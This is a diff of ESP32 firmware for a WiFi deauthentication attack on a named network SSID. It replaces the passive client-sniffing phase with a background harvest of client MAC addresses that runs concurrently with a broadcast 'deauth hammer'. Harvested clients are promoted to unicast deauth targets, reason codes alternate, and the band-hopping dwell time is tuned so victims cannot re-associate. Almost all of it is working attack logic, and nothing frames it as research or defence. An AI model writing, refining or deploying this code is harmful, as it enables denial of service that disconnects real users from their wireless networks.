@@ -6,12 +6,11 @@
 #define BUTTON_B_GPIO 28  // XIAO ESP32-C5 'B' (Boot) button, active-low
 
 static const char* TARGET_SSID = "Airtel_hars_3341";
-enum Phase { PHASE_SCAN, PHASE_CLIENTS, PHASE_BURST };
+enum Phase { PHASE_SCAN, PHASE_BURST };
 static Phase g_phase = PHASE_SCAN;
 
 static uint32_t last_scan_ms = 0;
 static uint32_t last_status_ms = 0;
-static uint32_t last_rescan_ms = 0;
 static uint32_t burst_rounds = 0;
 
 static uint8_t targetBSSIDs[deauth_mod::MAX_APS][6] = {0};
@@ -30,27 +29,22 @@ void check_button_reset() {
   }
 }
 
-static void merge_discovered_clients() {
-  for (size_t i = 0; i < deauth_mod::client_count(); i++) {
-    const deauth_mod::ClientResult *c = deauth_mod::client(i);
-    if (!c) continue;
+// Pull every MAC the harvest mailbox caught during the last rounds.
+// No dedicated sniff windows: discovery runs concurrently with the hammer.
+static void drain_harvested_clients() {
+  uint8_t mac[6];
+  while (deauth_mod::harvest_pop(mac)) {
     bool dup = false;
     for (size_t j = 0; j < clientCount; j++) {
-      if (memcmp(clientMacs[j], c->mac, 6) == 0) { dup = true; break; }
+      if (memcmp(clientMacs[j], mac, 6) == 0) { dup = true; break; }
     }
     if (!dup && clientCount < deauth_mod::MAX_CLIENTS) {
-      memcpy(clientMacs[clientCount], c->mac, 6);
+      memcpy(clientMacs[clientCount], mac, 6);
       clientCount++;
+      Serial.printf("[!] Client locked: %02X:%02X:%02X:%02X:%02X:%02X (round %lu)\n",
+          mac[0], mac[1], mac[2], mac[3], mac[4], mac[5],
+          (unsigned long)burst_rounds);
     }
-  }
-}
-
-static void print_locked_clients() {
-  Serial.printf("[!] Clients locked: %d\n", (int)clientCount);
-  for (size_t i = 0; i < clientCount; i++) {
-    Serial.printf("\t\\__ %02X:%02X:%02X:%02X:%02X:%02X\n",
-        clientMacs[i][0], clientMacs[i][1], clientMacs[i][2],
-        clientMacs[i][3], clientMacs[i][4], clientMacs[i][5]);
   }
 }
 
@@ -94,60 +88,26 @@ void loop() {
         }
         if (targetIndex > 0) {
           Serial.printf("[!] Targets found: %d\n", (int)targetIndex);
-          g_phase = PHASE_CLIENTS;
+          Serial.println("[!] Broadcast hammer + background harvest engaged");
+          deauth_mod::harvest_start(TARGET_SSID,
+              (const uint8_t *)targetBSSIDs, targetIndex);
+          g_phase = PHASE_BURST;
         }
       }
-      break;
-    }
-
-    case PHASE_CLIENTS: {
-      // Learn actual client MACs on each target band so we can send
-      // unicast deauths (broadcast deauths are ignored by modern stacks).
-      Serial.println("[*] Discovering clients on target bands (passive)...");
-      for (size_t i = 0; i < targetIndex; i++) {
-        esp_err_t err = deauth_mod::passiveClientScan(targetBSSIDs[i], 5000);
-        if (err == ESP_OK) {
-          deauth_mod::ScanDebug dbg;
-          deauth_mod::last_scan_debug(dbg);
-          Serial.printf("    ch-scan: rx=%lu data=%lu probes=%lu\n",
-              (unsigned long)dbg.rx_total,
-              (unsigned long)dbg.rx_data,
-              (unsigned long)dbg.rx_probe);
-          merge_discovered_clients();
-        } else {
-          Serial.printf("[!] client scan err: %s\n", esp_err_to_name(err));
-        }
-      }
-      if (clientCount == 0) {
-        Serial.println("[!] No clients captured yet -> broadcast-only for now");
-        Serial.println("[!] (will re-sniff during burst, deauths make clients probe)");
-      } else {
-        print_locked_clients();
-      }
-      Serial.println("[!] Entering interleaved burst (both bands)");
-      g_phase = PHASE_BURST;
       break;
     }
 
     case PHASE_BURST: {
-      // If we still don't know client MACs, re-sniff every 10s: the broadcast
-      // deauths make the client probe/reassociate, which is when it's loudest
-      // and easiest to capture (directed probes for the target SSID).
-      if (clientCount == 0 && now - last_rescan_ms >= 10000) {
-        last_rescan_ms = now;
-        Serial.println("[*] Re-sniffing for clients...");
-        for (size_t i = 0; i < targetIndex; i++) {
-          deauth_mod::passiveClientScan(targetBSSIDs[i], 3000);
-          merge_discovered_clients();
-        }
-        if (clientCount > 0) print_locked_clients();
-      }
+      // Victim identification runs concurrently with the deauth hammer:
+      // kicked clients probe/auth/assoc, and the rx callback catches those
+      // during our normal band dwells. Drain and promote to unicast targeting.
+      drain_harvested_clients();
 
       // Alternate reason codes: 1 (unspecified) / 2 (previous auth no
       // longer valid) -- some stacks apply different reconnect backoff.
       uint16_t reason = (burst_rounds & 1) ? 1 : 2;
-      // Dwell per visit: ~20 reps (~40-80ms) so the radio actually settles
-      // and transmits on the right band, then hop. The other band's clean
+      // Dwell per visit: ~20 reps (~25ms) so the radio settles and actually
+      // transmits on the right band, then hop. The other band's clean
       // window stays far below the ~100-200ms a re-association needs.
       for (size_t i = 0; i < targetIndex; i++) {
         esp_err_t err = deauth_mod::send_deauth_hop(
